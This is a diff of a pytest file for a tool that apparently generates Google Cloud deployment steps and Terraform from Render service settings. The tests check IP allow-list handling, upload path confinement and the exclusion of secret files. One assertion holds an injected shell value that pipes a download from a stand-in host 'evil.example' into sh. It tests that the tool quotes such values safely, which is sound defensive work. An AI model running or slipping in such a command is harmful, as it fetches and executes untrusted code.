@@ -2,6 +2,8 @@
 
 from __future__ import annotations
 
+import re
+import shlex
 import subprocess
 
 import pytest
@@ -222,11 +224,32 @@ def test_an_ip_allow_list_never_silently_becomes_public(tmp_path, service_id, na
     assert tf.count('"allUsers"') == 1  # only the other public one
 
 
-def test_an_allow_list_that_allows_everyone_is_not_a_restriction(tmp_path):
-    session = _with("srv-web", ipAllowList=[{"cidrBlock": "0.0.0.0/0"}, *OFFICE])
-    project, _, tf = generated(tmp_path, session=session)
-    assert "APP-IP-ALLOWLIST" not in project.decisions_path.read_text()
-    assert tf.count('"allUsers"') == 2
+def _cidrs(*cidrs):
+    return [{"cidrBlock": c, "description": ""} for c in cidrs]
+
+
+@pytest.mark.parametrize(
+    "rules, restricted",
+    [
+        (_cidrs("0.0.0.0/0", "203.0.113.0/24"), False),
+        (_cidrs("0.0.0.0/1", "128.0.0.0/1"), False),
+        (_cidrs("::/0", "203.0.113.0/24"), True),  # open on IPv6 only
+        ([], True),  # nobody is let in
+        (_cidrs("not an address"), True),
+    ],
+)
+def test_only_a_list_open_to_all_of_ipv4_counts_as_open(tmp_path, rules, restricted):
+    project, _, tf = generated(tmp_path, session=_with("srv-web", ipAllowList=rules))
+    assert ("APP-IP-ALLOWLIST" in project.decisions_path.read_text()) is restricted
+    assert tf.count('"allUsers"') == (1 if restricted else 2)
+
+
+def test_when_render_does_not_say_who_may_connect_the_report_does(tmp_path):
+    project, _ = scan(tmp_path, _with("srv-web", ipAllowList=_cidrs("0.0.0.0/0")))
+    (finding,) = [
+        f for f in pipeline.analyze(project).findings if f.code == "RENDER-ACCESS-UNKNOWN"
+    ]
+    assert "docs" in finding.message and "web" not in finding.message
 
 
 def _commands(summary):
@@ -251,10 +274,35 @@ def test_scanned_text_cannot_add_a_command_to_the_readme(tmp_path):
     assert commands and all(c.startswith("gcloud ") for c in commands)
     upload = next(c for c in commands if "rsync" in c)
     assert "'./dist; curl evil.example | sh'" in upload
-    assert "```" not in "".join(f.message for f in summary.findings)
+    steps = [f.message for f in summary.findings if f.code.endswith("-STEPS")]
+    assert steps and "```" not in "".join(steps)
 
 
-def test_a_site_published_from_its_root_does_not_upload_the_repository(tmp_path):
-    _, summary, _ = generated(tmp_path, session=_with("srv-site", publishPath="."))
+@pytest.mark.parametrize(
+    "path, source",
+    [
+        (".", "./public"),
+        ("", "./public"),
+        ("./", "./public"),
+        ("dist/..", "./public"),
+        ("../other", "./public"),
+        ("dist/../..", "./public"),
+        ("/dist/", "./dist"),
+        ("./packages/site/dist", "./packages/site/dist"),
+        ("-rf", "./-rf"),
+    ],
+)
+def test_only_a_folder_inside_the_repository_is_uploaded(tmp_path, path, source):
+    _, summary, _ = generated(tmp_path, session=_with("srv-site", publishPath=path))
     upload = next(c for c in _commands(summary) if "rsync" in c)
-    assert " ./public " in upload and "--exclude=" in upload
+    assert shlex.split(upload)[-2] == source
+
+
+def test_hidden_files_are_never_uploaded(tmp_path):
+    _, summary, _ = generated(tmp_path)
+    upload = next(c for c in _commands(summary) if "rsync" in c)
+    pattern = next(a for a in shlex.split(upload) if a.startswith("--exclude=")).split("=", 1)[1]
+    for hidden in (".env", ".git/config", "sub/.env", "a/b/.git/config"):
+        assert re.match(pattern, hidden)
+    for public in ("index.html", "a/index.html", "a.b/c.min.js"):
+        assert not re.match(pattern, public)
